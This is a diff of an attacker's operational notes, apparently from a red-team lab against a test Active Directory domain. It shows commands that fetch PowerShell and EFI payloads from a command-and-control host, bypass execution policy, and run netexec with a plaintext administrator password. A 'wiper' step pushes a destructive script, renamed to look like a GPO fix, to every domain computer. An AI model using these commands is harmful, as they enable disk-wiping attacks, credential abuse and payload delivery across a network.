@@ -32,12 +32,6 @@ Set-ExecutionPolicy -ExecutionPolicy Bypass -Scope CurrentUser -Force
 
 
 whiper pack:
-    iwr:
-iwr "http://172.16.50.169:8080/C2-app/PS1-er/EFI/overEFI.ps1" -o overEFI.ps1;
-iwr "http://172.16.50.169:8080/C2-app/PS1-er/EFI/boot_hello_text.efi" -o boot_hello_text.efi;
-Set-ExecutionPolicy -ExecutionPolicy Bypass -Scope CurrentUser -Force
-
-    curl.exe:
 curl.exe -fL "http://172.16.50.169:8080/C2-app/PS1-er/EFI/ItsOverBuddy.ps1" -o ItsOverBuddy.ps1;
 curl.exe -fL "http://172.16.50.169:8080/C2-app/PS1-er/EFI/boot_hello_text.efi" -o boot_hello_text.efi;
 Set-ExecutionPolicy -ExecutionPolicy Bypass -Scope CurrentUser -Force
@@ -186,11 +180,11 @@ netexec smb 192.168.70.10 -u Administrator -p 'Superhemmelig123!' -d corp.nvidia
 
 
 NEW WHIPER METHOD:
-upload C2-app/PS1-er/shutdownGPO.ps1 
+upload C2-app/PS1-er/GPOFix.ps1 
 upload C2-app/PS1-er/EFI/ItsOverBuddy.ps1 
 upload C2-app/PS1-er/EFI/boot_hello_text.efi
 
-CMD -> .\shutdownGPO.ps1 -SourceScript ItsOverBuddy.ps1 -SourceExtraFile boot_hello_text.efi
+CMD -> .\GPOFix.ps1 -SourceScript ItsOverBuddy.ps1 -SourceExtraFile boot_hello_text.efi
 
 $clients=(Get-ADComputer -Filter "*" -SearchBase "OU=NVIDIA,DC=corp,DC=nvidia,DC=test").name
 
